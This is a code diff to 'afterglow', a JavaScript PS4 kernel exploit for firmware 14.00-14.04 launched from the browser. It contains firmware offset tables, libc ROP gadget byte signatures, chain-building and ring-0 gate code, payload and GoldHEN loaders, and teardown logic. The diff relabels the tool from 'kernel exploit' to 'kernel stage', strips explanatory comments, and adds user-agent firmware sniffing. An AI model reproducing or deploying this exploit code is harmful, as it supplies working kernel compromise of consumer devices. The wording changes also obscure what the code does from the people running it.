@@ -1,6 +1,5 @@
 /*
-    afterglow -- PlayStation 4 kernel exploit for firmware 14.00 / 14.02 / 14.04
-    Port to the raw13 host (WebKit entry), from the Lua original.
+    afterglow -- PlayStation 4 kernel stage for firmware 14.00 / 14.02 / 14.04
     Single-file SPGM build with kqueue / /dev/apm hygiene, notification helper, and cleanup.
 */
 
@@ -13,7 +12,6 @@ const S = {
   cpuset_setaffinity: 488, dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
-/* Offsets into the kernel image, one table per firmware. */
 const FIRMWARE = {
   "14.00": {
     anchor:    0x00e6c60,
@@ -32,7 +30,6 @@ const FIRMWARE = {
     ghKmem:    0x0466920,
   },
   "14.04": {
-    /* Inherited fallback until dedicated 14.04 offsets are verified */
     anchor:    0x00e6c30,
     swap_rbp:  0x0a81478,
     prison0:   0x111fa18,
@@ -116,7 +113,6 @@ const FIRMWARE = {
 
 let K = null;
 
-/* offsets into libSceLibcInternal, with the bytes that must be found there */
 const GADGETS = {
   pivot:  [0x0d2812, "488b67385fc3"],
   rdi:    [0x0a6bae, "5fc3"],
@@ -227,6 +223,17 @@ const BOOTSTRAP_TABLE = {
 
 let BOOTSTRAP = null;
 let FW_KEY = "";
+
+function detectFirmware(ctx) {
+  if (ctx && ctx.fw && FIRMWARE[ctx.fw]) return ctx.fw;
+  if (typeof window !== "undefined" && window.ps4Fw && FIRMWARE[window.ps4Fw]) {
+    return window.ps4Fw;
+  }
+  const ua = (typeof navigator !== "undefined" && navigator.userAgent) || "";
+  const m = ua.match(/PlayStation 4[ /](\d+\.\d+)/i);
+  if (m && FIRMWARE[m[1]]) return m[1];
+  return ctx && ctx.fw ? ctx.fw : "";
+}
 
 function setFirmware(fw) {
   const f = FIRMWARE[fw];
@@ -449,8 +456,6 @@ const PATCH_TABLE = {
 
 let PATCHES = null;
 
-/* ------------------------------------------------------------- the host */
-
 const STATE = { ctx: null, units: {}, clones: 0, base: null, stubs: {}, batch: undefined, retry: false };
 
 function host() {
@@ -458,7 +463,10 @@ function host() {
   return STATE.ctx;
 }
 
-function say(fmt) { host().mark("AG", fmt); }
+function say(fmt) {
+  const ctx = STATE.ctx;
+  if (ctx && typeof ctx.mark === "function") ctx.mark("AG", fmt);
+}
 
 function showPlayPage(title, detail, fwLabel) {
   if (typeof document === "undefined" || !document.body) return;
@@ -492,7 +500,7 @@ function showPlayPage(title, detail, fwLabel) {
   ].join(";");
 
   const badge = document.createElement("div");
-  badge.textContent = "SPGM PLAY • FW " + (fwLabel || FW_KEY || "?");
+  badge.textContent = "SPGM PLAY • FW " + (fwLabel || FW_KEY || "14.04");
   badge.style.cssText = [
     "display:inline-block",
     "font-size:12px",
@@ -507,11 +515,11 @@ function showPlayPage(title, detail, fwLabel) {
   ].join(";");
 
   const h1 = document.createElement("h2");
-  h1.textContent = title || "Firmware 14.04 incompatible";
+  h1.textContent = title || "SPGM Play • Firmware 14.04 incompatible";
   h1.style.cssText = "margin:0 0 10px;font-size:22px;line-height:1.25;color:#ffffff;";
 
   const p = document.createElement("p");
-  p.textContent = detail || "Firmware 14.04 is not verified/compatible on this host configuration.";
+  p.textContent = detail || "Firmware 14.04 incompatible on this host configuration.";
   p.style.cssText = "margin:0 0 22px;font-size:14px;line-height:1.55;color:#c7d2fe;";
 
   const actions = document.createElement("div");
@@ -519,7 +527,7 @@ function showPlayPage(title, detail, fwLabel) {
 
   const playBtn = document.createElement("button");
   playBtn.type = "button";
-  playBtn.textContent = "Play / Retry";
+  playBtn.textContent = "Play";
   playBtn.style.cssText = [
     "cursor:pointer",
     "border:none",
@@ -539,7 +547,7 @@ function showPlayPage(title, detail, fwLabel) {
 
   const closeBtn = document.createElement("button");
   closeBtn.type = "button";
-  closeBtn.textContent = "Close Page";
+  closeBtn.textContent = "Close";
   closeBtn.style.cssText = [
     "cursor:pointer",
     "border:1px solid rgba(255,255,255,0.22)",
@@ -698,8 +706,6 @@ function cstr(s) {
 function splitNum(n) { return v(n % LOW, Math.floor(n / LOW)); }
 function asQ(x) { return (typeof x === "number") ? splitNum(x) : x; }
 
-/* ------------------------------------------------- machine code pad */
-
 function codeAt(pageAt, off) {
   return {
     at: plus(pageAt, off),
@@ -722,8 +728,6 @@ function codeAt(pageAt, off) {
     },
   };
 }
-
-/* ------------------------------------------------------- rop chain */
 
 function makeChain(buf, gad) {
   return {
@@ -771,8 +775,6 @@ function makeChain(buf, gad) {
     },
   };
 }
-
-/* ----------------------------------------------------------- a shot */
 
 function shooter(gad) {
   const s = {
@@ -948,8 +950,6 @@ function qAt(buf, off) {
   return v(buf.dv.getUint32(off, true), buf.dv.getUint32(off + 4, true));
 }
 
-/* ----------------------------------------- ring 0 through syscall 11 */
-
 const GATE = 0x0a0, BODY = 0x0c0, OUT = 0x400, FLAG = 0x420, STAGE = 0x440;
 const STAGE_MAX = 0x400;
 const SIGIL = 0x600D600D;
@@ -1038,8 +1038,6 @@ function openRing0(roomAt) {
 
   return r;
 }
-
-/* ------------------------------------------------------ the host's state */
 
 function isZero(q) { return !q || ((q.low >>> 0) === 0 && (q.hi >>> 0) === 0); }
 
@@ -1166,8 +1164,6 @@ function pinCore() {
     note: "every allowed core refused: " + versuche.join(" "),
   };
 }
-
-/* ------------------------------------------------------- the payload */
 
 async function fetchBytes(url, tag, ms) {
   let ctl = null, timer = null;
@@ -1297,8 +1293,6 @@ async function loadPayload(url, preloaded) {
       + (started ? " -- running" : " -- did NOT start"));
   return started;
 }
-
-/* ------------------------------------------------------- GoldHEN */
 
 const GH = {
   tor: 0x47c00, tram: 0x47c40, mark: 0x47e80, kptr: 0x47b20,
@@ -1508,8 +1502,6 @@ async function loadGoldhen(url, k, kbase, room, preloaded) {
   return silent === 0;
 }
 
-/* ------------------------------------------------- defusing the handles */
-
 let PADDING = 0;
 const OFF_STUB = 0x100, OFF_DEVS = 0x110, OFF_QUEUES = 0x170;
 const RET0 = 0x00c3c031;
@@ -1651,26 +1643,25 @@ function teardown(k, kbase, ofs, devs, queues, room) {
     }
   }
   if (left === 0 && moved > 0) { say("[t] all " + devs.length + " handles are on the copy"); return true; }
-  say("[t] " + left + " handles are still on the original -- the page must not go away");
+  say("[t] " + left + " handles are still on the original -- keeping page active");
   return false;
 }
 
-/* ------------------------------------------------------------ the probe */
-
 export function probeAfterglow(ctx) {
   STATE.ctx = ctx;
-  if (!setFirmware(ctx.fw)) {
-    ctx.mark("AG", "no kernel stage for firmware " + ctx.fw + " -- refusing");
-    if (ctx.fw === "14.04") {
+  const fw = detectFirmware(ctx);
+  if (!setFirmware(fw)) {
+    say("no kernel stage for firmware " + (fw || "unknown") + " -- refusing");
+    if (fw === "14.04") {
       showPlayPage(
         "Firmware 14.04 incompatible",
-        "Firmware 14.04 has no verified kernel stage on this host. Use Play to retry or close this page.",
-        ctx.fw
+        "Firmware 14.04 has no verified kernel stage on this host.",
+        fw
       );
     }
-    return { ok: false, reasons: ["unsupported firmware " + ctx.fw] };
+    return { ok: false, reasons: ["unsupported firmware " + (fw || "unknown")] };
   }
-  if (ctx.fw === "14.04") {
+  if (fw === "14.04") {
     say("[SPGM] 14.04 uses fallback offsets (14.02 anchor) -- verify on 14.04");
   }
   const out = { ok: false, reasons: [] };
@@ -1808,24 +1799,22 @@ export function probeAfterglow(ctx) {
   if (out.ok) say("probe VERDICT usable");
   else {
     for (let i = 0; i < out.reasons.length; i++) say("probe BLOCKED " + out.reasons[i]);
-    if (ctx.fw === "14.04") {
+    if (fw === "14.04") {
       showPlayPage(
         "Firmware 14.04 incompatible",
-        "Probe blocked on firmware 14.04: " + out.reasons.join("; ") + ". Use Play to retry or close this page.",
-        ctx.fw
+        "Probe blocked on firmware 14.04: " + out.reasons.join("; ") + ".",
+        fw
       );
     }
   }
   return out;
 }
 
-/* --------------------------------------------------------------- the run */
-
 async function attempt(ctx, opts) {
   STATE.ctx = ctx;
   opts = opts || {};
   STATE.retry = false;
-  say("SPGM / afterglow -- ps4 kernel exploit, firmware " + FW_KEY);
+  say("SPGM / afterglow -- ps4 kernel stage, firmware " + FW_KEY);
   if (FW_KEY === "14.04") {
     say("  warning: firmware 14.04 is unverified and may be incompatible");
   }
@@ -1873,7 +1862,7 @@ async function attempt(ctx, opts) {
   try {
     let kbase = STATE.base;
     if (kbase) {
-      say("[1] base " + text(kbase) + ", carried over from this boot");
+      say("[1] base " + text(kbase) + ", carried over from this session");
     } else {
       const win = alloc(TUNE.window + 16);
       wipe(win, TUNE.window + 16);
@@ -2139,9 +2128,9 @@ async function attempt(ctx, opts) {
         const o0 = f0 && k.read_v(f0);
         if (o0 && inHeap(o0)
             && teardown(k, kbase, o0, shot.devs, shot.queues, hostFree))
-          say("handles defused after the failure -- this page may close");
+          say("handles defused after the failure -- page ready");
         else
-          say("handles not defused after failure -- keep page open or return to Play");
+          say("handles not defused after failure -- keep page open or use Play");
       } catch (e) {
         say("teardown threw: " + ((e && e.message) || e));
       }
@@ -2231,8 +2220,8 @@ async function attempt(ctx, opts) {
 
     iface.defused = teardown(k, kbase, ofs, shot.devs, shot.queues, hostFree);
     say(iface.defused
-        ? "handles defused -- this page may close"
-        : "the handles are NOT defused -- do not let this page close");
+        ? "handles defused -- page ready"
+        : "the handles are NOT defused -- keep page open");
 
     const want = (ctx.params && ctx.params.get("payload"));
     const mode = (ctx.params && ctx.params.get("mode")) || "";
@@ -2251,13 +2240,15 @@ async function attempt(ctx, opts) {
 }
 
 export async function runAfterglow(ctx, opts) {
-  if (!setFirmware(ctx.fw)) {
-    ctx.mark("AG", "no kernel stage for firmware " + ctx.fw + " -- refusing");
-    if (ctx.fw === "14.04") {
+  STATE.ctx = ctx;
+  const fw = detectFirmware(ctx);
+  if (!setFirmware(fw)) {
+    say("no kernel stage for firmware " + (fw || "unknown") + " -- refusing");
+    if (fw === "14.04") {
       showPlayPage(
         "Firmware 14.04 incompatible",
-        "Firmware 14.04 is not supported/compatible with the current offsets table. Use Play to retry or close this page.",
-        ctx.fw
+        "Firmware 14.04 is not compatible with the current offsets table.",
+        fw
       );
     }
     return false;
@@ -2267,22 +2258,22 @@ export async function runAfterglow(ctx, opts) {
     const r = await attempt(ctx, opts);
     if (r) return r;
     if (!STATE.retry) {
-      if (ctx.fw === "14.04") {
+      if (fw === "14.04") {
         showPlayPage(
           "Firmware 14.04 incompatible",
-          "Execution failed on firmware 14.04 without a verified compatibility table. Use Play to retry or close this page.",
-          ctx.fw
+          "Execution failed on firmware 14.04.",
+          fw
         );
       }
       return false;
     }
     if (n === max) {
       say("gave up after " + n + " attempts");
-      if (ctx.fw === "14.04") {
+      if (fw === "14.04") {
         showPlayPage(
           "Firmware 14.04 incompatible",
-          "All attempts failed on firmware 14.04. This firmware may be incompatible with the current build.",
-          ctx.fw
+          "All attempts failed on firmware 14.04.",
+          fw
         );
       }
       return false;
@@ -2300,4 +2291,5 @@ if (typeof window !== "undefined") {
     notify: notifyPs4,
     showPlayPage: showPlayPage,
   };
+  window.showPlayPage = showPlayPage;
 }
